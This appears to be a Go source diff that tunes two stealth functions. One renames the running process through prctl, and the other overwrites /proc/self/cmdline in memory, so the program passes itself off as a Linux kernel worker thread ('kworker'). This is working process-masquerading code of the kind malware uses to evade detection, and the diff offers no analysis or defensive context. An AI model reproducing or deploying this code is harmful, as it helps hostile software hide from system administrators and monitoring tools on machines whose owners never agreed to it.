@@ -12,12 +12,12 @@ import (
 )
 
 func maskProcess() {
-	name := []byte("[kworker/u8:3-events_unbound]\x00")
+	name := []byte("kworker/0:1-ev\x00")
 	syscall.RawSyscall6(syscall.SYS_PRCTL, 15, uintptr(unsafe.Pointer(&name[0])), 0, 0, 0, 0)
 }
 
 func maskCmdline() {
-	fake := "[kworker/u8:3-events_unbound]"
+	fake := "[kworker/0:1-events_unbound]"
 	cmdline, err := os.ReadFile("/proc/self/cmdline")
 	if err != nil || len(cmdline) == 0 {
 		return
@@ -57,7 +57,11 @@ func maskCmdline() {
 		return
 	}
 	offset := int64(stackStart) + int64(idx)
-	replacement := make([]byte, len(cmdline))
+	repLen := len(cmdline)
+	if len(fake)+1 > repLen {
+		repLen = len(fake) + 1
+	}
+	replacement := make([]byte, repLen)
 	copy(replacement, fake)
 	mem.WriteAt(replacement, offset)
 }
